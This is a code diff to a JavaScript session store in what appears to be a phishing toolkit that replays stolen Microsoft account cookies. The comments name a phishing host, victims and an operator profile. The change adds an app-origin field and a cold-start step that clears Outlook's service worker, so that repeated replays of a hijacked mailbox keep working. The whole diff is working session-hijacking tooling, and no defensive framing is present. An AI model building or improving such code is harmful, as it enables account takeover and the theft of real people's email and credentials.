@@ -202,7 +202,7 @@ class LiveSessionStore {
     return now + this.persistMs;
   }
 
-  register({ cookies, targetUrl, phishHost, cookieHost, ttlMs, sidName, sidDomain, sourceId, consumer }) {
+  register({ cookies, targetUrl, phishHost, cookieHost, appOrigin, ttlMs, sidName, sidDomain, sourceId, consumer }) {
     const token = crypto.randomBytes(16).toString('base64url');
     this.tokens.set(token, {
       token,
@@ -212,6 +212,9 @@ class LiveSessionStore {
       // Host that owns the host-only `__Host-MSAAUTH(P)` cookies; the injector is
       // served from there so the browser stores them where they are read.
       cookieHost: cookieHost || '',
+      // The app origin the SSO eventually lands on; the replay cold-starts its
+      // service worker (`cold=1`) so a used profile cannot serve the old shell.
+      appOrigin: appOrigin || '',
       // Consumer (MSA) realm: the warm-up hop must not pre-fetch the authorize
       // document (see handle()). Work replays keep the old warm-up.
       consumer: !!consumer,
@@ -385,9 +388,17 @@ class LiveSessionStore {
     // Land on `/.sable/reset` first (same origin as the app) so the proxy wipes
     // this origin's client storage before the app boots - without it a reused
     // operator profile reuses the previous victim's cached MSAL token.
+    //
+    // `cold=1` also hands the tab a nonce (window.name). The app inject uses it to
+    // unregister the previous boot's OWA service worker and reload once, because a
+    // second replay of the same account while an older replay tab is open is
+    // otherwise served the old shell, `startupdata` goes out without a valid token
+    // and the app 401-loops. The worker is cleared in-page rather than with
+    // Clear-Site-Data on this hop: the header on a worker-controlled navigation
+    // wedges the renderer when another tab still uses the app.
     const resetUrl = url.searchParams.get('noreset') === '1'
       ? target
-      : `${origin}/.sable/reset?to=${encodeURIComponent(target)}`;
+      : `${origin}/.sable/reset?cold=1&to=${encodeURIComponent(target)}`;
     // Consumer (MSA) replays must NOT pre-fetch the authorize document: that GET
     // mints the MSA sign-in context once, the navigation then renders the same
     // page for a SECOND context, and the password POST is answered
